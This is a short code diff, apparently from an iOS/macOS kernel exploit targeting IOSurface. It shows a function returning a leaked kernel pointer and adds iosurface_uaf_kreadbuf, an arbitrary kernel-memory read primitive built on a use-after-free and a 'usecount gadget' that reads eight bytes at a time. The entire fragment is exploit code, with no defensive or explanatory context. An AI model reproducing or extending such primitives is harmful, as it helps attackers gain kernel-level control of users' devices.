@@ -574,3 +574,18 @@ uint64_t iosurface_get_kptr_leak(void)
 {
     return g_kptr_leak;
 }
+
+int iosurface_uaf_kreadbuf(uint64_t kaddr, void *output, size_t size)
+{
+    if (!g_uaf_ready || !g_iosurface_connect) return -1;
+    uint8_t *out = (uint8_t *)output;
+    size_t off = 0;
+    while (off < size) {
+        uint64_t val = iosurface_usecount_gadget_read(
+            g_iosurface_connect, g_uaf_surface_id, kaddr + off);
+        size_t chunk = (size - off < 8) ? (size - off) : 8;
+        memcpy(out + off, &val, chunk);
+        off += chunk;
+    }
+    return 0;
+}
